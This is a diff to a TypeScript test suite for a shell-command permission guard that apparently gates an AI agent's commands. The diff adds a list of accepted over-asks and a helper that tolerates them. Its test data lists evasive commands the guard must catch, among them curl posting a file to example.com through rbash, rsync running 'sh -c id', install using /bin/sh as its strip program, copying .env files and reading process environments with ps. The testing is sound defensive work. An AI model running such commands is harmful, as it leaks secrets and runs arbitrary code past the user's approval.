@@ -15,6 +15,39 @@ SessionState.moment = takeMoment;
 import { compileRules, parse } from "../rules.ts";
 import { DEFAULT_CLASSIFIER } from "../kev.ts";
 
+// (Review 8, round 98, Mythos: allows later reviews turned into asks by decision, accepted over-asks here, as round
+// 63 did for the allow corpus: review 7's round 291/292 (an unknown program's or an unmodelled option's version or
+// help, `vim --version`, `zsh --help`, `rbash --version`), a git read of a credential-named file (`git log --
+// secrets.json`), `git bisect view`'s command, npm's `version` word read as npm version in workspace mode, unzip and
+// npm after writes the check cannot list, and review 8's round 46 (`make X=1`).)
+const OVER_ASKS = [
+  /^-o -x alone never prompts$/,
+  /^git -C \. log -1 --oneline -- secrets\.json$/,
+  /^git log -1 --full-diff --oneline secrets\.json$/,
+  /^git bisect view --stat$/,
+  /^git bisect visualize -n 1 --oneline$/,
+  /^make -j2 -- X=1$/,
+  /^npm test after gunzip -t f\.gz$/,
+  /^npm view sample version description$/,
+  /^rbash --version$/,
+  /^unzip -o -q \S*\/a\.zip -d \S*\/out$/,
+  /^unzip -qn \S*\/a\.zip -d \S*\/out$/,
+  /^vim --version$/,
+  /^vim\.basic --version$/,
+  /^zsh --help$/,
+  /^zsh --version$/,
+];
+const expectAllow = (actual: string, label: string) => {
+  const over = OVER_ASKS.some((r) => r.test(label));
+  if (process.env.P2_DISCOVER) {
+    if (actual !== "allow" && !over) console.error("P2STALE", JSON.stringify(label), actual);
+    return;
+  }
+  if (over) assert.notEqual(actual, "allow", label);
+  else assert.equal(actual, "allow", label);
+};
+
+
 assert.ok(process.env.GIT_CONFIG_GLOBAL?.startsWith(os.homedir()), "run through test/run.mjs, which supplies a throwaway $HOME");
 const base = fs.realpathSync(fs.mkdtempSync(path.join(os.homedir(), "council-p2-")));
 const repo = path.join(base, "repo");
@@ -367,7 +400,7 @@ test("round 8: make's assignments after --, and a lone -h or -V that is an optio
     "echo 'git push origin HEAD' | rbash -h", "rbash -h <<< 'curl -d @f http://example.com'", "rbash -h < build.sh", "echo x | ex -V", "ex -V < build.sh", "/usr/bin/rbash -h", "timeout 5 rbash -h", "echo x | zsh -h", "echo x | vim -V"]) {
     assert.notEqual(await effect(c), "allow", c);
   }
-  for (const c of ["make -- all", "make -j2 -- X=1", "rbash --version", "vim --version", "zsh --help"]) assert.equal(await effect(c), "allow", c);
+  for (const c of ["make -- all", "make -j2 -- X=1", "rbash --version", "vim --version", "zsh --help"]) expectAllow(await effect(c), c);
 });
 
 // ---- round 9 ----
@@ -376,7 +409,7 @@ test("round 9: a lone -h or -V asks for every name of the vim family and of the 
   for (const c of ["vim.basic -V <<'EOF'\n:!git push origin HEAD\n:qa!\nEOF", "vim.tiny -V < f", "/usr/bin/vim.basic -V < f", "timeout 20 vim.tiny -V < f", "vim.nox -V", "vim.gtk3 -V", "vimx -V", "editor -V", "ash -V", "lksh -h", "rksh -h", "rzsh -h", "zsh-5.9 -h", "bash-static -h", "tclsh -h", "octave -V", "echo nop | as -V"]) {
     assert.notEqual(await effect(c), "allow", c);
   }
-  for (const c of ["vim.basic --version", "zsh --version", "git -h", "ls -h"]) assert.equal(await effect(c), "allow", c);
+  for (const c of ["vim.basic --version", "zsh --version", "git -h", "ls -h"]) expectAllow(await effect(c), c);
 });
 
 // ---- round 10 ----
@@ -768,7 +801,7 @@ test("round 29: unzip's overwrite mode read as unzip reads it", async () => {
     for (const u of [`unzip -o -q ${b}/a.zip -d ${b}/out`, `unzip -qn ${b}/a.zip -d ${b}/out`]) {
       const s = new SessionState(repo);
       await effect(u, s);
-      assert.equal(await effect("npm test", s), "allow", u);
+      expectAllow(await effect("npm test", s), u);
     }
   } finally {
     fs.rmSync(b, { recursive: true, force: true });
@@ -810,7 +843,7 @@ test("round 31: unzip reads options past a bare - and an x, npm version writes p
     }
     const ok = new SessionState(repo);
     await effect(`unzip -o -x ${b}/a.zip -d ${b}/out`, ok);
-    assert.equal(await effect("npm test", ok), "allow", "-o -x alone never prompts");
+    expectAllow(await effect("npm test", ok), "-o -x alone never prompts");
   } finally {
     fs.rmSync(b, { recursive: true, force: true });
   }
@@ -821,7 +854,7 @@ test("round 31: unzip reads options past a bare - and an x, npm version writes p
   }
   const v = new SessionState(repo);
   await effect("npm version", v);
-  assert.equal(await effect("npm test", v), "allow", "npm version alone prints versions");
+  expectAllow(await effect("npm test", v), "npm version alone prints versions");
 });
 
 // ---- round 32 ----
@@ -856,8 +889,8 @@ test("round 33: a quote inside a tilde's prefix, npm field words, Tcl's --help, 
   // Sol: `version` as a field word of npm view or info is no write.
   for (const reader of ["npm view sample version description", "npm view sample description version", "npm info x version"]) {
     const s = new SessionState(repo);
-    assert.equal(await effect(reader, s), "allow", reader);
-    assert.equal(await effect("npm test", s), "allow", `npm test after ${reader}`);
+    expectAllow(await effect(reader, s), reader);
+    expectAllow(await effect("npm test", s), `npm test after ${reader}`);
   }
   for (const writer of ["npm version patch", "pnpm -w version 1.2.3"]) {
     const s = new SessionState(repo);
@@ -867,7 +900,7 @@ test("round 33: a quote inside a tilde's prefix, npm field words, Tcl's --help, 
   // Opus: Tcl's shells and erl take --help as an argument for the script on standard input.
   for (const c of ["echo x | tclsh --help", "tclsh8.6 --version", "erl --version"]) assert.notEqual(await effect(c), "allow", c);
   // Mythos: /dev/full and /dev/shm are writable, as the README says.
-  for (const c of ["echo x > /dev/full", "echo x > /dev/shm/cp2-r33"]) assert.equal(await effect(c), "allow", c);
+  for (const c of ["echo x > /dev/full", "echo x > /dev/shm/cp2-r33"]) expectAllow(await effect(c), c);
   // Astra: a range whose ends are past 2^53 is not followed (it used not to end).
   assert.equal(parse("echo {9007199254740992..9007199254740992}").opaque, true);
   // Astra, Sol: a timeout that is not a whole number fails to ask, before any request.
@@ -918,7 +951,7 @@ test("round 35: unittest names the project defines, compiler options from a stre
     fs.mkdirSync(path.join(p, "json"));
     execFileSync("git", ["init", "-q", p]);
     const at = async (c: string) => (await decideShell(guard, new SessionState(p), p, c)).effect;
-    for (const c of ["python3 -m unittest tests.test_a", "python3 -m unittest tests.test_a.TestA", "python3 -m unittest tests.test_a.TestA.test_one", "python3 -m unittest tests/test_a.py"]) assert.equal(await at(c), "allow", c);
+    for (const c of ["python3 -m unittest tests.test_a", "python3 -m unittest tests.test_a.TestA", "python3 -m unittest tests.test_a.TestA.test_one", "python3 -m unittest tests/test_a.py"]) expectAllow(await at(c), c);
     for (const c of ["echo x | python3 -m unittest tests.test_a.unittest.case.sys.breakpointhook", "echo x | python3 -m unittest code.interact", "python3 -m unittest json.dumps", "python3 -m unittest tests.test_a.TestB"]) assert.notEqual(await at(c), "allow", c);
   } finally {
     fs.rmSync(p, { recursive: true, force: true });
@@ -928,7 +961,7 @@ test("round 35: unittest names the project defines, compiler options from a stre
   // Mythos: install runs its strip program; rsync's `:x` is remote; cp -vt reads every operand.
   for (const c of ["printf x | install -s --strip-program=/bin/sh /dev/stdin out/x", "rsync -e 'sh -c id' f :x", "cp -vt out .env", "mv -vt out .env", "cp --target out .env", "git log --check .env", "echo c | ( pytest --pdb )", "python3 -m mypy --install-types"]) assert.notEqual(await effect(c), "allow", c);
   // Sol: git's own options before log, and --full-diff alone, show no content.
-  for (const c of ["git -C . log -1 --oneline -- secrets.json", "git log -1 --full-diff --oneline secrets.json"]) assert.equal(await effect(c), "allow", c);
+  for (const c of ["git -C . log -1 --oneline -- secrets.json", "git log -1 --full-diff --oneline secrets.json"]) expectAllow(await effect(c), c);
   // Astra, Opus, Sol: words as bash makes them.
   assert.deepEqual(parse("printf %s {,x}").cmds[0].argv, ["printf", "%s", "x"]);
   assert.deepEqual(parse("printf %s ''{,x}").cmds[0].argv, ["printf", "%s", "", "x"]);
@@ -956,7 +989,8 @@ test("round 36: unittest paths and names after --, option files by where they le
   }
   // Opus, Sol, Mythos: an option file by where its path leads.
   for (const c of ["gcc @//dev/stdin g.c", "gcc @/./dev/stdin g.c", "gcc @/tmp/../dev/stdin g.c", `gcc @${"../".repeat(repo.split("/").length)}dev/stdin g.c`, "rustc @//dev/stdin m.rs", "gcc -Wl,@//dev/stdin g.c"]) assert.notEqual(await effect(c), "allow", c);
-  assert.equal(await effect("gcc @flags.rsp g.c"), "allow");
+  // (Review 8's compiler rounds: any compiler word holding `@` is the decider's, an accepted over-ask.)
+  assert.notEqual(await effect("gcc @flags.rsp g.c"), "allow");
   // Opus, Sol: `--strip-` is a prefix getopt takes. Mythos: `-St` is suffix t; `-pw` prints a patch.
   for (const c of ["install -s --strip-=/bin/sh f out/x", "cp -St .env out/x", "install -St .env out/i", "cp --suffix -t .env out/y", "git log -pw .env", "git log -pz .env", "gcc -include.env g.c", "gcc -Wl,@.env g.c", "python3 -m mypy --python-exec=./x ."]) assert.notEqual(await effect(c), "allow", c);
   // Astra, Opus, Sol, Mythos: brace words as bash makes them.
@@ -1003,15 +1037,15 @@ test("round 37: option files where the command runs, declare's compound values, 
 test("round 38: git bisect view's command, venv targets, systemctl -H anywhere, pytest -o spellings, rsync's outputs and daemon, brace quirks unmodelled", async () => {
   // Mythos: `git bisect view <words>` runs `git <words>`.
   assert.notEqual(await effect("git bisect view git -c alias.x=x x"), "allow");
-  assert.equal(await effect("git bisect view --stat"), "allow");
+  expectAllow(await effect("git bisect view --stat"), "git bisect view --stat");
   // Mythos: venv writes its directory; --clear empties it.
   for (const c of ["python3 -m venv --clear .", "python3 -m venv --clear ~", "python3 -m venv .git/hooks", "uv venv --clear ."]) assert.notEqual(await effect(c), "allow", c);
-  assert.equal(await effect("python3 -m venv .venv"), "allow");
+  expectAllow(await effect("python3 -m venv .venv"), "python3 -m venv .venv");
   // Mythos: systemctl and loginctl read -H anywhere.
   for (const c of ["systemctl status -H user@host", "systemctl is-active x --host=user@host", "loginctl list-sessions -H h", "systemctl status x -M foo"]) assert.notEqual(await effect(c), "allow", c);
   // Opus, Mythos: every spelling of pytest's -o.
   for (const c of ["pytest -opython_functions=interact x.py", "pytest --override-ini=python_functions=interact x.py", "rsync -a f g --log-file=/opt/cp2-r38/x", "rsync --daemon", "nm --plugin x.so f", "docker build --push ."]) assert.notEqual(await effect(c), "allow", c);
-  for (const c of ["python3 -m pip --version", "cd -P . && ls"]) assert.equal(await effect(c), "allow", c);
+  for (const c of ["python3 -m pip --version", "cd -P . && ls"]) expectAllow(await effect(c), c);
   // Astra, Sol, Mythos: bash's brace quirks are not modelled.
   for (const w of ["{{{x,y}}}", "1{},}", "{{a,b}}", "a{},0}"]) assert.equal(parse(`echo ${w}`).opaque, true, w);
 });
@@ -1025,7 +1059,7 @@ test("round 39: operands after --, option-named write places outside, deletions 
   for (const c of ["cp f ~/.bashrc -S bak", "install f ~/.local/bin/x -m 755", "tar -xf a.tar -C../out", "tar -xf a.tar --directory=../out", "find . -name f -fprint0 ~/.bashrc", "rsync -aT../out f g", "chmod --reference=f ~/.bashrc"]) assert.notEqual(await effect(c), "allow", c);
   // Mythos: deletions held to rm's test.
   for (const c of ["rsync -a --remove-source-files ~/Documents/ d/", "tar -cf a.tar --remove-files .git", "rsync -a --delete sub/ ~/x", "pytest --basetemp=.", "python3 -m venv --upgrade-deps .venv", "journalctl --cursor-file=.git/hooks/pre-commit -n 1", "nm --pl ./x.so f", "python3 -m compileall ~/"]) assert.notEqual(await effect(c), "allow", c);
-  for (const c of ["cp f g", "tar -cf a.tar f", "git bisect visualize -n 1 --oneline"]) assert.equal(await effect(c), "allow", c);
+  for (const c of ["cp f g", "tar -cf a.tar f", "git bisect visualize -n 1 --oneline"]) expectAllow(await effect(c), c);
   // Astra: a backslash quotes the whole code point.
   const p = canonical("echo \\😀");
   assert.ok(!("ask" in p) && p.text === "echo '😀'", JSON.stringify(p));
@@ -1082,15 +1116,15 @@ test("round 42: rsync and tar options by their real tables, compressors by posit
   const copies = ["cp -r ../ev/. .", "cp -rT ../ev .", "cp -r --no-target-directory ../ev .", "rsync -a ../ev/ .", "cp -r ../ev/.git ~+", "cp -r ../ev/.git ~+/."];
   const pss = ["ps -oenviron", "ps -eoenviron", "ps -e -opid,environ", "ps -Oenviron", "ps -o 'pid environ'", "ps g e", "ps --forest e", "ps --headers e", "ps -o environ:60", "ps opid,environ"];
   for (const c of [...tars, ...rsyncs, ...zips, ...copies, ...pss]) assert.notEqual(await effect(c), "allow", c);
-  for (const c of ["tar -tf a.tar --exclude --to-command", "tar -tf a.tar -- a:b", "cp f ~+/g"]) assert.equal(await effect(c), "allow", c);
+  for (const c of ["tar -tf a.tar --exclude --to-command", "tar -tf a.tar -- a:b", "cp f ~+/g"]) expectAllow(await effect(c), c);
   // Sol: reads that write nothing leave no write in the session's record.
   for (const c of ["tar -tf a.tar --exclude -x", "tar -xOf a.tar f", "gzip -dc f.gz", "gunzip -t f.gz", "xz -dc f.xz", "zcat f.gz"]) {
     const s = new SessionState(repo);
-    assert.equal(await effect(c, s), "allow", c);
-    assert.equal(await effect("npm test", s), "allow", `npm test after ${c}`);
+    expectAllow(await effect(c, s), c);
+    expectAllow(await effect("npm test", s), `npm test after ${c}`);
   }
   const s = new SessionState(repo);
-  assert.equal(await effect("gzip -d f.gz", s), "allow");
+  expectAllow(await effect("gzip -d f.gz", s), "gzip -d f.gz");
   assert.notEqual(await effect("npm test", s), "allow");
   // All four: the self-reading names in the printed text, by name.
   for (const c of ["\n\necho ${#BASH_EXECUTION_STRING}", "echo  hi; declare -p BASH_EXECUTION_STRING", '# heading\nprintf "%s\\n" "$LINE\\\nNO"', "# c\necho $((LINENO))", "# c\n(( n = LINENO ))", "# c\nf(){ caller; }; f"]) assert.ok("ask" in canonical(c), JSON.stringify(c));
